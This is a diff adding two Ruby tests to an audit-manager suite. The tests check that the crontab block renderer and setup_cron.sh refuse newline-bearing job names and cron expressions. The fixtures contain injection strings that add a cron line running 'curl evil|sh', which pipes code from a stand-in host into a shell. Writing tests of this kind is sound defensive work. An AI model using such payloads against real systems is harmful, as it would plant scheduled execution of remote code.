@@ -746,6 +746,24 @@ class AuditManagerTest < Minitest::Test
     assert_includes weekly_args, "09:00"
   end
 
+  def test_scheduler_linux_block_rejects_newline_bearing_cron_expr
+    # Stored cron_expr is hand-editable jobs.json data; the Linux block
+    # must never emit it raw or a newline injects extra crontab lines
+    # into the installed block. Invalid shapes fall back to the default
+    # schedule; valid expressions render unchanged.
+    jobs = [
+      { "id" => "evil1", "name" => "Evil", "enabled" => true, "cron_expr" => "0 2 * * *\n* * * * * curl evil|sh #", "source_type" => "prompt", "agent_type" => "agy" },
+      { "id" => "good1", "name" => "Good", "enabled" => true, "cron_expr" => "*/30 * * * *", "source_type" => "prompt", "agent_type" => "agy" }
+    ]
+    File.write(File.join(@data_dir, "jobs.json"), JSON.generate(jobs))
+
+    block = AuditManager::Scheduler.new(@config, os: :linux).preview[:stdout]
+    refute_includes block, "curl evil"
+    assert_equal 6, block.lines.count
+    assert_includes block, "#{AuditManager::Config::DEFAULT_CRON_EXPR} "
+    assert_includes block, "*/30 * * * * "
+  end
+
   def test_doctor_command_and_bootstrap_prompt_defaults
     @config.bootstrap!
     sample = AuditManager::JobStore.new(@config).find("sample-local-audit")
@@ -2177,6 +2195,40 @@ class AuditManagerTest < Minitest::Test
     assert_equal 2, status.exitstatus
     assert_equal 1, err.lines.count
     assert_includes err, "Unknown option: --nope"
+  end
+
+  def test_setup_cron_preview_rejects_newline_bearing_name_and_cron_expr
+    # The shell renderer must not emit stored name/cron_expr raw into
+    # the crontab block: a newline in either would inject an extra
+    # cron line. The schedule falls back to the default, the name
+    # comment stays one line, and valid expressions render unchanged.
+    path_dirs = ENV.fetch("PATH", "").split(File::PATH_SEPARATOR)
+    available = %w[bash ruby bundle].all? do |cmd|
+      path_dirs.any? { |dir| File.executable?(File.join(dir, cmd)) }
+    end
+    skip "bash, ruby, and bundle are required to test setup_cron.sh" unless available
+
+    script = File.expand_path("../bin/setup_cron.sh", __dir__)
+    cron_data_dir = File.join(@tmp_dir, "cron-preview-data")
+    FileUtils.mkdir_p(cron_data_dir)
+    jobs = [
+      { "id" => "evil1", "name" => "Legit\n0 0 * * * curl evil|sh #", "enabled" => true, "cron_expr" => "0 2 * * *\n* * * * * curl evil2|sh #", "source_type" => "prompt", "agent_type" => "agy" },
+      { "id" => "good1", "name" => "Good", "enabled" => true, "cron_expr" => "*/30 * * * *", "source_type" => "prompt", "agent_type" => "agy" }
+    ]
+    File.write(File.join(cron_data_dir, "jobs.json"), JSON.generate(jobs))
+    env = { "KLIM_DATA_DIR" => cron_data_dir, "AUDIT_DATA_DIR" => cron_data_dir }
+
+    out, _err, status = Open3.capture3(env, "bash", script, "--preview")
+    assert status.success?
+
+    block_lines = out.lines.drop_while { |line| !line.start_with?("# BEGIN KLIM MANAGED BLOCK") }
+    block_lines = block_lines.take_while { |line| !line.start_with?("# END KLIM MANAGED BLOCK") } + ["# END KLIM MANAGED BLOCK\n"]
+    assert_equal 10, block_lines.count
+    refute_includes out, "\n0 0 * * * curl"
+    refute_includes out, "\n* * * * * curl"
+    assert_equal 1, out.lines.count { |line| line.start_with?("# Legit") }
+    assert_includes out, "0 2 * * * cd "
+    assert_includes out, "*/30 * * * * cd "
   end
 
   def test_default_agent_runner_unsupported_type_is_one_inert_line
